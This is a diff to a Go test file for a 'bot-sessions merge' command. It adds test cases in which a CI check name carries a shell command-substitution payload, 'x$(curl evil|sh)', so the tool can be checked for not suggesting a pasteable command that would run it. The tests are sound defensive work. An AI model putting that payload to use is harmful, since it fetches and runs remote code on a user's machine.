@@ -269,6 +269,10 @@ func TestMergeSkipCheck(t *testing.T) {
 			"PR #20: skipping failed CI check check (macos-latest)\nmerging PR #20\n", "", []int{20}},
 		{"one left unnamed", []gh.Check{macos, windows}, []string{"--skip-check", "check (macos-latest)"}, "",
 			`bot-sessions merge: PR #20 at sha20 has failed CI checks: check (windows-latest); to merge without them, run bot-sessions merge 20 --skip-check "check (macos-latest)" --skip-check "check (windows-latest)"` + "\nbot-sessions merge: merged nothing\n", nil},
+		{"name a shell expands", []gh.Check{{Name: "x$(curl evil|sh)", Status: "COMPLETED", Conclusion: "FAILURE"}}, nil, "",
+			"bot-sessions merge: PR #20 at sha20 has failed CI checks: x$(curl evil|sh); to merge without them, name each one with --skip-check\nbot-sessions merge: merged nothing\n", nil},
+		{"name a shell expands, named", []gh.Check{{Name: "x$(curl evil|sh)", Status: "COMPLETED", Conclusion: "FAILURE"}}, []string{"--skip-check", "x$(curl evil|sh)"},
+			"PR #20: skipping failed CI check x$(curl evil|sh)\nmerging PR #20\n", "", []int{20}},
 		{"running check named", []gh.Check{running}, []string{"--skip-check", "check (ubuntu-latest)"}, "",
 			"bot-sessions merge: PR #20 at sha20 has CI checks that are still running: check (ubuntu-latest); run gh pr checks 20 --repo <owner>/<repo> --watch\nbot-sessions merge: merged nothing\n", nil},
 	} {
